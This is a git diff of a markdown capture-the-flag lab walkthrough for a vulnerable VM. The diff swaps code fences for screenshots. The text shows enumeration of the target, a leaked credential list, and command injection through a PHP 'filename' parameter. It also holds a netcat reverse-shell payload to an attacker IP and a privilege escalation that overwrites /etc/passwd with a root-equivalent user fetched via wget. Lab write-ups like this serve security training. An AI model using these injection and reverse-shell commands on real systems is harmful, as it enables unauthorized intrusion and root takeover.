@@ -91,9 +91,9 @@ The objective was to identify exposed services, discover hidden information with
 
 Started with an Nmap scan against the target to identify open ports and running services.
 
-```bash
 nmap 10.0.0.181
-```
+
+<img width="653" height="277" alt="Screenshot 2026-11-23 174522" src="https://github.com/user-attachments/assets/0a262548-66b0-48d1-8d97-fb51eb4261e1" />
 
 The scan identified one open TCP port:
 
@@ -117,21 +117,21 @@ Finding:
 
 Accessed the target web application:
 
-```text
 http://10.0.0.181
-```
+
+<img width="1211" height="600" alt="Screenshot 2026-12-16 113942" src="https://github.com/user-attachments/assets/35c96433-789c-47ed-9981-90e0d86802a4" />
 
 The website displayed the default Apache2 Debian page.
 
 Performed directory enumeration using DirBuster.
 
+<img width="1270" height="260" alt="Screenshot 2026-11-24 170642" src="https://github.com/user-attachments/assets/7e364e33-8b85-4773-aaa6-31d4d5d922f6" />
+
 Finding:
 
 A hidden JavaScript file named:
 
-```text
 foo.js
-```
 
 was discovered.
 
@@ -141,17 +141,15 @@ The file was selected for further source code analysis because it could contain 
 
 Opened the discovered JavaScript file:
 
-```text
 http://10.0.0.181/foo.js
-```
+
+<img width="1018" height="344" alt="Screenshot 2026-11-24 165842" src="https://github.com/user-attachments/assets/5b525375-4b19-4753-b6ee-ee4b1f7186ab" />
 
 Inspected the source code and identified a Base64-encoded string.
 
 The script contained a function named:
 
-```javascript
 function generate_secret()
-```
 
 The function performed multiple encoding operations on a string.
 
@@ -168,25 +166,23 @@ Reversed the encoding process to recover the hidden text.
 
 The decoded result was:
 
-```text
 floatingintheether
-```
+
+<img width="718" height="454" alt="Screenshot 2026-11-24 170023" src="https://github.com/user-attachments/assets/63dbe4d0-bd98-48e0-9866-e308ebabd591" />
 
 This string appeared to represent a hidden directory on the web server.
 
 Accessed the discovered path:
 
-```text
 http://10.0.0.181/floatingintheether/
-```
+
+<img width="1217" height="598" alt="Screenshot 2026-12-16 114230" src="https://github.com/user-attachments/assets/abcb0152-1f0b-489a-8836-e572cfba83a7" />
 
 Finding:
 
 The server returned:
 
-```text
 403 Forbidden
-```
 
 This indicated that the directory existed but direct directory access was restricted.
 
@@ -196,9 +192,9 @@ Performed a targeted directory scan against the discovered path.
 
 Executed:
 
-```bash
 dirb http://10.0.0.181/floatingintheether -x .php,.txt,.html,.bak,.conf
-```
+
+<img width="1211" height="646" alt="Screenshot 2026-12-16 114347" src="https://github.com/user-attachments/assets/a27d92b8-f032-4f7c-8d86-ff9aea9da450" />
 
 The scan identified two important files:
 
@@ -217,21 +213,17 @@ Both files were selected for further investigation.
 
 Accessed the discovered PHP file:
 
-```text
 http://10.0.0.181/floatingintheether/testing.php
-```
+
+<img width="1118" height="370" alt="Screenshot 2026-11-24 165624" src="https://github.com/user-attachments/assets/8a20774b-f967-4db1-9f8f-0af40b06b9a1" />
 
 The application displayed the following message:
 
-```text
 Please specify the name of the file with filename parameter to delete
-```
 
 This indicated that the PHP application expected a parameter named:
 
-```text
 filename
-```
 
 The parameter appeared to control a file operation.
 
@@ -241,15 +233,14 @@ Further testing was required to identify whether the parameter was vulnerable.
 
 Accessed the discovered users.txt file:
 
-```text
 http://10.0.0.181/floatingintheether/users.txt
-```
+
+<img width="880" height="410" alt="Screenshot 2026-11-24 165658" src="https://github.com/user-attachments/assets/9ca24d39-20fa-49d9-b94a-8ed23f0e71e6" />
 
 The file contained multiple usernames and associated passwords.
 
 Important discovered credentials:
 
-```text
 Jenny: ExYyprD
 Matt: XmBGD385
 John: stG4ZUM4mF
@@ -264,7 +255,6 @@ Kushak: aW60aGVdcg
 Peter: bLWpUmYpe3
 Corry: Pkj8d2d2n
 Sandra: 2Yk2mWgE4
-```
 
 Finding:
 
@@ -280,17 +270,15 @@ The report identified Local File Inclusion (LFI) behavior and demonstrated that 
 
 The following URL was used to test command execution:
 
-```text
 http://10.0.0.181/floatingintheether/testing.php?filename=users.txt;ip a
-```
+
+<img width="906" height="255" alt="Screenshot 2026-12-16 114614" src="https://github.com/user-attachments/assets/f81f9c71-524e-4144-a03b-29b962315769" />
 
 The semicolon was used to separate the filename value from an additional operating system command.
 
 The command:
 
-```bash
 ip a
-```
 
 returned network interface information from the target.
 
@@ -306,27 +294,21 @@ Used the identified command injection vulnerability to establish a reverse shell
 
 The attacking machine IP was:
 
-```text
 10.0.0.68
-```
 
 The listening port was:
 
-```text
 1234
-```
 
 Started a Netcat listener:
 
-```bash
 nc -lvnp 1234
-```
 
 Triggered the reverse connection through the vulnerable PHP parameter:
 
-```text
 http://10.0.0.181/floatingintheether/testing.php?filename=users.txt;nc -e /bin/bash 10.0.0.68 1234
-```
+
+<img width="1280" height="598" alt="Screenshot 2026-11-23 193157" src="https://github.com/user-attachments/assets/5de69225-54c4-4558-9bc1-aaa5f65cc323" />
 
 Finding:
 
@@ -340,15 +322,13 @@ After the reverse connection was established, investigated the current user cont
 
 Executed:
 
-```bash
 whoami
-```
+
+<img width="1274" height="538" alt="Screenshot 2026-11-23 193215" src="https://github.com/user-attachments/assets/047f50c3-c4c9-432e-ad0d-154683f8e0b9" />
 
 Output:
 
-```text
 www-data
-```
 
 Finding:
 
@@ -362,17 +342,15 @@ Inspected the system's local user account configuration.
 
 Executed:
 
-```bash
 cat /etc/passwd
-```
+
+<img width="722" height="368" alt="Screenshot 2026-11-24 165359" src="https://github.com/user-attachments/assets/bb99f864-64c6-4492-a5c4-1458813c5f57" />
 
 Finding:
 
 A local user named:
 
-```text
 kushak
-```
 
 was identified.
 
@@ -386,15 +364,13 @@ Used the discovered username and password to switch to the kushak account.
 
 The report shows the following command:
 
-```bash
 su kushak
-```
+
+<img width="608" height="184" alt="Screenshot 2026-11-24 165516" src="https://github.com/user-attachments/assets/81bf5c04-2cfb-421c-94cd-6ab677a32a6a" />
 
 Provided the recovered password:
 
-```text
 aW60aGVdcg
-```
 
 Successfully obtained access as the kushak user.
 
@@ -412,9 +388,7 @@ Investigated the sudo permissions available to the kushak user.
 
 Executed:
 
-```bash
 sudo -l
-```
 
 Finding:
 
@@ -422,9 +396,7 @@ The sudo configuration allowed the kushak user to execute all commands as root w
 
 The important permission was:
 
-```text
 (ALL : ALL) ALL
-```
 
 This represented unrestricted root-level sudo access.
 
@@ -438,9 +410,9 @@ The objective was to create an additional user with root-equivalent privileges.
 
 Generated a SHA-512 password hash using OpenSSL:
 
-```bash
 openssl passwd -6 "kiran"
-```
+
+<img width="1146" height="160" alt="Screenshot 2026-11-24 165326" src="https://github.com/user-attachments/assets/fc37b9e8-4057-4981-8ddf-32af74ae7ebd" />
 
 The generated password hash was included in the new user entry.
 
@@ -463,15 +435,11 @@ Started a Python HTTP server on the attacking machine to host the modified passw
 
 Executed:
 
-```bash
 python -m http.server 80
-```
 
 The file was made available through:
 
-```text
 http://10.0.0.71/passwd
-```
 
 Finding:
 
@@ -485,9 +453,9 @@ Used Wget from the target machine to download the modified passwd file.
 
 Executed:
 
-```bash
 wget http://10.0.0.71/passwd
-```
+
+<img width="602" height="158" alt="Screenshot 2026-11-24 165238" src="https://github.com/user-attachments/assets/7fcfe66e-3ee1-401e-9e2d-57178e1c2926" />
 
 Finding:
 
@@ -501,9 +469,9 @@ Used the kushak user's unrestricted sudo permissions to replace the original sys
 
 Executed:
 
-```bash
 sudo mv passwd /etc/passwd
-```
+
+<img width="1102" height="412" alt="Screenshot 2026-11-24 165212" src="https://github.com/user-attachments/assets/ea2ba4de-caa7-491e-b261-7e46450e1de8" />
 
 Explanation:
 
@@ -521,29 +489,23 @@ Finding:
 
 Switched to the newly created account:
 
-```bash
 su kiran
-```
+
+<img width="640" height="158" alt="Screenshot 2026-11-24 170907" src="https://github.com/user-attachments/assets/4d22582d-3279-4422-a5d6-b0c2077ebf89" />
 
 Provided the configured password:
 
-```text
 kiran
-```
 
 Because the account had UID/GID 0, it provided root-equivalent privileges.
 
 Verified the current user:
 
-```bash
 whoami
-```
 
 Output:
 
-```text
 root
-```
 
 Successfully obtained root access to the target machine.
 
@@ -553,33 +515,25 @@ Successfully obtained root access to the target machine.
 
 After obtaining root access, navigated to the root user's home directory.
 
-```bash
 cd /root
-```
 
 Listed the available files:
 
-```bash
 ls
-```
 
 Discovered:
 
-```text
 flag.txt
-```
 
 Retrieved the final flag:
 
-```bash
 cat flag.txt
-```
+
+<img width="418" height="118" alt="Screenshot 2026-11-24 165044" src="https://github.com/user-attachments/assets/7ab80cae-9775-427b-89fb-39e3c4970df7" />
 
 **Final Flag:**
 
-```text
 26fb4c4fe3447b824662fd3bdde8933d
-```
 
 The final flag was successfully retrieved.
 
